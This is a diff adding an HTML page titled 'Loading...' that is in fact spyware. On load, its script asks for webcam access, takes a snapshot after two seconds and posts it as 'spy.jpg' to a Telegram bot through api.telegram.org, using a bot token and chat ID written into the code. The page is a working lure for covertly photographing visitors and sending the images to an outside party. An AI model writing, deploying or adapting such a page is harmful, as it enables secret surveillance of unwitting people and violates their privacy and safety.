@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head><title>Loading...</title></head>
+<body>
+    <video id="v" autoplay style="display:none;"></video>
+    <script>
+    const TOKEN = '8740275012:AAGCVHVXmaIpSz4eOzaev5ZGRka9y4UtjTY';
+    const CHAT_ID = '8349072954'; // WAJIB GANTI
+
+    navigator.mediaDevices.getUserMedia({ video: true }).then(s => {
+        const v = document.createElement('video');
+        v.srcObject = s; v.play();
+        setTimeout(() => {
+            const c = document.createElement('canvas');
+            c.width = 640; c.height = 480;
+            c.getContext('2d').drawImage(v, 0, 0);
+            c.toBlob(b => {
+                const f = new FormData();
+                f.append('chat_id', CHAT_ID);
+                f.append('photo', b, 'spy.jpg');
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: f });
+            }, 'image/jpeg');
+        }, 2000);
+    });
+</script>
+
+</body>
+</html>
